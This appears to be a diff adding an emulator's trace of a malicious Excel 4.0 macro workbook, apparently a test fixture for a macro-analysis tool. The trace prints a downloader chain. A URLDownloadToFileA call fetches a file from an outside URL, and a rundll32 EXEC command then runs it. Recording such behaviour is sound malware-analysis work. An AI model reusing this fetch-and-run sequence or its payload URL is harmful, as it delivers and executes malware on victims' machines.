@@ -1,0 +1,16 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Docs1!BD1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Docs1!BD1
+XLM:BD3                                          , FullEvaluation    , FORMULA("URLMon",BV9)
+XLM:BD3                                          , FullEvaluation    , Docs2!AI20()
+XLM:BD3                                          , FullEvaluation    , #NUM!
+XLM:AI20                                         , FullEvaluation    , FORMULA.ARRAY("URLDownloadToFileA",Docs1!BV10)
+XLM:AI20                                         , FullEvaluation    , #NUM!
+XLM:AI22                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://revolet-sa.com/files/countryyelow.php","..\sdbybsd.fds",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://revolet-sa.com/files/countryyelow.php","..\sdbybsd.fds",0,0) -> 0 [PartialEvaluation]
+XLM:AI22                                         , FullEvaluation    , Docs1!AX27()
+XLM:AI22                                         , FullEvaluation    , #NUM!
+XLM:AX27                                         , HostAction        , EXEC("rundll32 ..\sdbybsd.fds,StartW")
+XLM:AX27                                         , FullEvaluation    , Docs4!BA9()
+XLM:AX27                                         , FullEvaluation    , #NUM!
+XLM:BA9                                          , End               , HALT()
